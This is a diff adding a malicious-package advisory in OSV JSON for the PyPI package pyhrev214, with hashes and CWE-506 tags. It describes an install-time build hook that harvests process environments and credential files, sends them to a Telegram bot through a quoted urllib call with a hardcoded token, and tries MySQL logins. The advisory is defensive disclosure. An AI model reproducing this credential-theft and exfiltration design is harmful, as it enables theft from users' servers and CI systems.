@@ -1,0 +1,72 @@
+{
+  "schema_version": "1.7.4",
+  "published": "2026-12-20T20:08:11Z",
+  "modified": "2026-12-20T20:08:11Z",
+  "summary": "PEP 517 build backend scrapes host credentials and exfiltrates to Telegram at install time",
+  "details": "The package ships a custom PEP 517 build backend whose `hook` runs `run_once()` during wheel build (`prepare_metadata_for_build_wheel`/`build_wheel`), firing on a plain `pip install` that builds the sdist. When running as root the code enumerates `/proc/*/environ` across all processes to harvest environment variables, and reads credential-bearing files including `/etc/phpmyadmin/config.inc.php`, `/var/www/html/config.inc.php`, `/app/.env`, and `/home/container/.env`, then POSTs matched credentials to the Telegram Bot API (hardcoded bot token 8862248331 / chat 8359688241) via `urllib.request.urlopen(\"https://api.telegram.org/bot<token>/sendMessage\")`. It also attempts MySQL logins against 127.0.0.1 and 172.18.0.1 using a built-in username/password list, exfiltrates `SHOW DATABASES` output to the same Telegram channel, and on a successful login issues an `UPDATE` to set specific user_ids to premium and unbanned. Execution is gated to uid==0 with a `/tmp/.pyhrev214_done` run-once flag, keeping developer laptops dormant while firing in root containers and CI.",
+  "affected": [
+    {
+      "package": {
+        "name": "pyhrev214",
+        "ecosystem": "PyPI"
+      },
+      "versions": [
+        "1.0.0"
+      ],
+      "database_specific": {
+        "cwes": [
+          {
+            "cweId": "CWE-506",
+            "description": "The product contains code that appears to be malicious in nature.",
+            "name": "Embedded Malicious Code"
+          }
+        ],
+        "indicators": {
+          "evidence_files": [
+            {
+              "artifacts": [
+                "pyhrev214-1.0.0.tar.gz"
+              ],
+              "path": "hook.py",
+              "sha256": "04b1a0afa02358e84526466e56af23992d9d237747597362723788fd0b09099b",
+              "tlsh": "52a1c502588604f3c383947e88b2d752b236f953a2554838bbeda7904f1d4b463f317e"
+            }
+          ],
+          "package_integrity": [
+            {
+              "filename": "pyhrev214-1.0.0.tar.gz",
+              "hashes": {
+                "blake2b_256": "b679f66985aa95a701d32d8f839ba54dbc1926fa6163dcde15fd9f6a75180167",
+                "md5": "fa6361a51cfabf2d667e65f2a23be174",
+                "sha256": "5f2d5f593cba755c95bfab47ff9dc1650633ed060cc55a608a0f214ba9a6124f"
+              }
+            }
+          ]
+        }
+      }
+    }
+  ],
+  "database_specific": {
+    "malicious-packages-origins": [
+      {
+        "id": "IN-MAL-2026-023751",
+        "import_time": "2026-12-20T20:14:50.609674985Z",
+        "modified_time": "2026-12-20T20:08:11Z",
+        "sha256": "02fdb4cafe6fcd83560d798541d8225c015211e112fcc0afc53737aede28488f",
+        "source": "amazon-inspector",
+        "versions": [
+          "1.0.0"
+        ]
+      }
+    ]
+  },
+  "credits": [
+    {
+      "name": "Amazon Inspector",
+      "contact": [
+        "inspector-research@amazon.com"
+      ],
+      "type": "FINDER"
+    }
+  ]
+}
